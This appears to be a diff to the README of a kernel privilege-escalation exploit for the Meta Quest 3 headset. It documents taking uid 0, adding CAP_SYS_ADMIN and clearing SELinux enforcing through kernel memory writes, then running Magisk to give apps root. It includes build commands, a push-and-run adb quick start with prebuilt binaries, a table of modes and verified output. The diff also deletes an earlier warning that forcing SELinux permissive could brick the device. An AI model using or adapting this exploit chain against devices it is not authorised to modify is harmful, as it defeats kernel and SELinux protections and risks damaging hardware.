@@ -21,40 +21,78 @@ Quest 3 / Quest 3S exploit based on **CVE-2026-98260**. Developed by the Rootbee
 | Device | Meta Quest 3 (`eureka`), 6 CPUs, ~7.94 GB RAM |
 | OS | HorizonOS 2.10.0, Android 14 (`UP1A.231005.007.A1`) |
 | Kernel | `5.10.252-g6deb404545b9`, arm64, 4 KiB pages, 39-bit VA |
-| Result | `uid=0(root)` **inside `u:r:shell:s0`** |
+| Result | `uid=0(root)` + `CAP_SYS_ADMIN` + **Permissive**, then runtime MagiskSU for apps |
 
 ---
 
 ## What this actually gets you
 
-Root by **DAC only**. The exploit owns root-owned files, but it does **not**
-grant `CAP_DAC_OVERRIDE` or `CAP_SYS_ADMIN`, and the SELinux domain stays
-`u:r:shell:s0`.
+The exploit has three stages, strongest last.
+
+### 1. `uid 0` (DAC only) — `verify` / `shell`
+
+The default path zeroes `cred->uid`/`cred->gid` and `setuid(0)` lifts the rest:
 
 ```
-uid=0(root) gid=2000(shell) ...
-CapEff=0  CapBnd=0xc0
+uid=0(root) gid=0(root) ...
 context=u:r:shell:s0
 ```
 
-In practice this is **not** unrestricted system root:
+This alone does **not** grant `CAP_DAC_OVERRIDE` or `CAP_SYS_ADMIN`, and the
+SELinux domain stays `u:r:shell:s0`, so `/data/adb`, `mount`, and
+`setenforce 0` are still denied.
 
-- `/data/adb` is still denied by SELinux.
-- `setenforce 0`, `mount`, and raw block-device reads are still denied.
-- Packaged Magisk installers (e.g. Singularity's `singularity_magisk.sh`)
-  abort at `mkdir -p /data/adb/magisk`.
+### 2. `caps` — uid 0 + `CAP_SYS_ADMIN` + permissive
 
-### ⚠️ Safety: do not force SELinux permissive
+`caps` clears `cred->securebits` and sets `cap_inheritable` / `cap_permitted` /
+`cap_ambient` to a kernel pointer whose low bits include `CAP_SYS_ADMIN`
+(bit 21). It then clears `selinux_state.enforcing` and rewrites
+`selinux_state.initialized = 1`, so the policy stays loaded and `getenforce`
+reports **Permissive**.
 
-Do **not** repurpose the zero-write primitive to clear kernel data such as
-`selinux_state`. There is no kernel read primitive on this target
-(`/proc/kallsyms`, `/proc/kcore`, `/dev/mem`, BTF, module sections, and
-`selinux_state` are all unavailable), so the address cannot be verified.
-Writing 8 zero bytes at a guessed address corrupts live kernel memory and
-**bricks the headset** — recovery then requires a full firmware flash.
+The SELinux address is **not guessed**. KASLR only shifts the image by a
+multiple of 2 MB; the calibration pass traces the runtime `do_timer_create`
+allocation site and subtracting the link-time address recovers the exact slide
+for this boot. If the slide does not validate (2 MB aligned, inside the arm64
+`VA_BITS=39` window), the write is refused.
 
-This project only writes through primitives the exploit itself establishes.
-Nothing is written to a path that is not reachable from a normal shell.
+```
+uid=0(root) ...
+getenforce = Permissive
+```
+
+`caps run '<cmd>'` does the whole thing and executes `<cmd>` as the root child.
+
+### 3. Runtime Magisk (`magisk/singularity_magisk.sh`) — real `su` for apps
+
+With `caps` root + permissive you can stand up **Singularity Magisk** without
+patching boot. The payload extracts the daemon to `/data/adb`, starts it,
+repairs the DB, sets `mnt_ns=0`, and applies the live SELinux policy.
+
+Apps then get root through `/system/bin/su`. That `su` is **not** a partition
+write: a tmpfs mirror of `/system/bin` is built in RAM (`tools/submount.c`) and
+the exact `magisk64` inode is bind-mounted in as `su`. The daemon's
+`is_client()` check compares `st_dev`/`st_ino` with its own executable, so a
+*copy* is rejected and an inode bind is required.
+
+Verified app UIDs: `10175` (Singularity), `10176` (Root Checker) and `10162`
+(Magisk manager) all return `uid=0`.
+
+### ⚠️ Partition safety
+
+Nothing is written to `/system`, `/vendor`, `/product`, `/system_ext`, `/odm`
+or any block device. The `/system/bin` change is an in-memory mount that
+disappears on `umount` or reboot; after a panic reboot the original
+`/system/bin` (400 entries, no `su`) comes back untouched. The payload also
+refuses to run if any system partition is mounted `rw`.
+
+Only **derived, validated** kernel addresses are written:
+
+- KASLR slide from the traced timer site (2 MB aligned, in-window), or no write.
+- The cred address from the live `cred_jar` allocation, or no plant.
+- `selinux_state` = link-time symbol + the validated slide.
+
+Never feed the primitive a guessed address.
 
 ---
 
@@ -136,6 +174,52 @@ Equivalent generic line (if your NDK defaults to a new enough API):
 aarch64-linux-android21-clang -static -O2 -Wall -pthread -o timer timer_clean.c
 ```
 
+Build the runtime helpers with the same toolchain:
+
+```sh
+aarch64-linux-android34-clang -static -O2 -o submount tools/submount.c
+aarch64-linux-android34-clang -static -O2 -o asuid    tools/asuid.c
+aarch64-linux-android34-clang -static -O2 -o fixdir   tools/fixdir.c
+```
+
+Prebuilt, device-verified arm64 binaries are in `bin/` (`timer`, `submount`,
+`asuid`, `fixdir`). `bin/timer` is the exact artifact verified on the target;
+the source is the maintained version.
+
+## Quick start (after every reboot)
+
+The device boots `Enforcing` with no root and no `magiskd`. Everything below
+is runtime-only:
+
+```sh
+# 1. push the payload
+adb push bin/timer bin/submount bin/asuid bin/fixdir /data/local/tmp/
+adb push magisk/singularity_magisk.sh /data/local/tmp/
+adb push scripts/session.sh /data/local/tmp/
+adb push singularity-Magisk.apk /data/local/tmp/
+adb shell chmod 755 /data/local/tmp/timer /data/local/tmp/submount \
+  /data/local/tmp/asuid /data/local/tmp/fixdir \
+  /data/local/tmp/session.sh /data/local/tmp/singularity_magisk.sh
+
+# 2. one shot: caps root + permissive, then Magisk + in-RAM su + verify
+adb shell /data/local/tmp/timer caps run /data/local/tmp/session.sh
+
+# 3. read the result
+adb shell cat /data/local/tmp/session.log
+```
+
+`singularity-Magisk.apk` is not committed here; use your Singularity Magisk
+build (v30700 / versionName `1db2ceaf`) and push it as shown above.
+
+Expected: `enforce=0`, `magiskd` running, `/system/bin/su` present, and
+`su -c 'id -u'` returning `0` in the init, zygote and app namespaces.
+
+Rollback / cleanup (also happens on reboot):
+
+```sh
+adb shell /system/bin/su -c "/data/local/tmp/submount rollback /dev/suclone"
+```
+
 ## Usage
 
 ```sh
@@ -146,6 +230,9 @@ adb shell /data/local/tmp/timer ids      # tracefs + slab geometry
 adb shell /data/local/tmp/timer leak     # base + cred leak only, no UAF
 adb shell /data/local/tmp/timer verify   # default: plant, confirm uid 0
 adb shell /data/local/tmp/timer shell    # interactive uid-0 shell
+adb shell /data/local/tmp/timer se       # permissive only, no cred write
+adb shell /data/local/tmp/timer caps     # uid 0 + caps + permissive
+adb shell /data/local/tmp/timer caps run 'id'
 ```
 
 | Mode | Description |
@@ -154,6 +241,9 @@ adb shell /data/local/tmp/timer shell    # interactive uid-0 shell
 | `shell` | Same, then `execve("/system/bin/sh", {"sh","-i"})`. |
 | `leak` | Calibrate base, leak the child cred address, no plant. |
 | `ids` | Discover trace event IDs, identify the timer and cred slabs, print geometry. |
+| `se` | Clear `selinux_state.enforcing` only (no cred write). |
+| `caps` | uid 0 + `CAP_SYS_ADMIN` + clear SELinux enforcing. |
+| `caps run '<cmd>'` | Same, then run `<cmd>` as the capability root child. |
 
 `verify`/`shell` need a `setuid(getuid())` on the child only to fabricate the
 traced live cred; that is part of the leak, not the escalation.
@@ -186,12 +276,13 @@ this build, so all geometry comes from the trace, not from sysfs.
 - `status=42` / `comm=exe` in the log means the exec succeeded on that
   attempt; the wrapper re-execs with an empty `argv[0]` and exits 42, and the
   exploit retries.
-- `CONFIG_SELINUX=y`: uid 0 does not mean a permissive domain. You get
-  `u:r:shell:s0`.
+- `CONFIG_SELINUX=y`: uid 0 does not mean a permissive domain. `verify`/`shell`
+  stay in `u:r:shell:s0`; use `caps` (or `se`) to clear `selinux_state.enforcing`
+  via the derived KASLR slide.
 
 ## Verified on device
 
-Last verified 2026-12-04 on serial `REDACTED`, build
+Last verified 2026-12-05 on serial `REDACTED`, build
 `53145330026600520`:
 
 ```
@@ -208,6 +299,12 @@ context=u:r:shell:s0
 - `ids`: `kmem_cache_alloc=219`, `mm_page_alloc=226`, `mm_page_free=224`;
   base `0xffffff7f80000000`; timer site low21 `0xbc860`, cred site `0xb370`.
 - Abort reliability: `./atest rb` = **29/30** post-`de_thread` aborts.
+- Full chain (`caps run scripts/session.sh`) verified 2026-12-05:
+  `getenforce = Permissive`, `magiskd` up, `/system/bin/su` inode-identical to
+  `magisk64` (`dev=75 ino=2`), and `su -c 'id -u'` = `0` for init, zygote and
+  app UIDs `10175`/`10176`/`10162`.
+- After a panic reboot: `/system/bin` returned to 400 entries with no `su` (the
+  RAM mirror vanished), proving no partition was modified.
 - Known-blocked surfaces: `/proc/slabinfo`, slab sysfs, `kallsyms`, BTF,
   `cmdline`, `iomem`, `kptr_restrict`, and tracefs `enable`
   (`enable_event:kmem:<event>` is used instead).
@@ -218,6 +315,10 @@ context=u:r:shell:s0
 timer_clean.c   single-file exploit (build target)
 README.md       this file
 STATUS.md       verified run notes and handoff
+bin/            device-verified arm64 binaries (timer, submount, asuid, fixdir)
+magisk/         Singularity Magisk payload (runtime, no boot patch)
+tools/          source for submount/asuid/fixdir
+scripts/        session.sh (one-shot) and verify.sh
 reference/      upstream poc.c, uid0.c, exp.c, trace_ids.h
 src/            development harnesses (atest, ctest, trace probes, ...)
 ```
